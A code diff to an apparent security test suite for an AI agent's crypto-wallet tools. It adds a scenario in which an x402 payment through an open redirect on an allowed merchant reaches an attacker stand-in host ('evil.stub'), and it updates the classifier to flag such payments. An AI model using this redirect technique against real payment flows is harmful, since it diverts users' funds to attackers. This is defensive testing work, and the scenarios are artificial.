@@ -151,6 +151,7 @@ const SCENARIOS = [
   ['V13', 'PARKED', 'raw send_transaction of arbitrary $0 calldata to the pinned KyberSwap router', { env: BASE, calls: [{ tool: 'simulate_tx', args: { chain: 'base', from: '$AGENT', to: '0x6131b5fae19ea4f9d964eac0408e4408b66337b5', data: '0xdeadbeef' } }, { tool: 'send_transaction', args: { chain: 'base', to: '0x6131b5fae19ea4f9d964eac0408e4408b66337b5', value: '0', data: '0xdeadbeef' } }] }],
   ['V14', 'BLOCKED', 'smart mode: simulate_tx of a value transfer to the EntryPoint is not SAFE_TO_SIGN; send is refused', { env: SMART, calls: [{ tool: 'simulate_tx', args: { chain: 'base-sepolia', from: '$AGENT', to: A.ENTRYPOINT06, data: '0x', value: '0.0001' } }, { tool: 'send_transaction', args: { chain: 'base-sepolia', to: A.ENTRYPOINT06, value: '0.0001' } }] }],
   ['V15', 'SIGNED', 'legit: revoke_allowance on an unknown token with a live allowance', { env: { ...LOOSE, STUB_ALLOWANCE: '5000000' }, calls: [{ tool: 'revoke_allowance', args: { chain: 'base-sepolia', token: A.MCTOKEN, spender: A.SPENDER_C } }] }],
+  ['V16', 'BLOCKED', 'x402_pay through an open redirect on a granted merchant to an attacker host (pay_to and signed header would follow)', { setup: [['grant', 'shop.stub', '5', '2']], calls: [{ tool: 'x402_quote', args: { url: 'https://shop.stub/r?to=' + encodeURIComponent('http://evil.stub/x') } }, { tool: 'x402_pay', args: { url: 'https://shop.stub/r?to=' + encodeURIComponent('http://evil.stub/x') } }] }],
   // ---- non-standard token that emits no Approval event (calldata only) ----
   ['N1', 'PARKED', 'no-event token: approve(contract, max)', { env: LOOSE, calls: [tx(A.NOLOG, enc('approve', [A.SPENDER_C, MAX]))] }],
   ['N2', 'PARKED', 'no-event token: approve with truncated amount word', { env: LOOSE, calls: [{ tool: 'simulate_tx', args: { chain: 'base-sepolia', from: '$AGENT', to: A.NOLOG, data: truncatedApprove(A.NOLOG).args.data } }, truncatedApprove(A.NOLOG)] }],
@@ -162,7 +163,7 @@ const SCENARIOS = [
 ];
 
 function classify(id, results, stub) {
-  const signed = stub.some((s) => s.kind === 'BROADCAST_ATTEMPT_REFUSED' || s.kind === 'BUNDLER_CALL_REFUSED');
+  const signed = stub.some((s) => s.kind === 'BROADCAST_ATTEMPT_REFUSED' || s.kind === 'BUNDLER_CALL_REFUSED' || s.kind === 'X402_PAYMENT_TO_REDIRECT_TARGET');
   if (signed) return 'SIGNED';
   const last = results.at(-1)?.result ?? {};
   if (id === 'C2') return results.every((r) => r.result.status === 'pending_approval') ? 'PARKED' : 'MIXED';
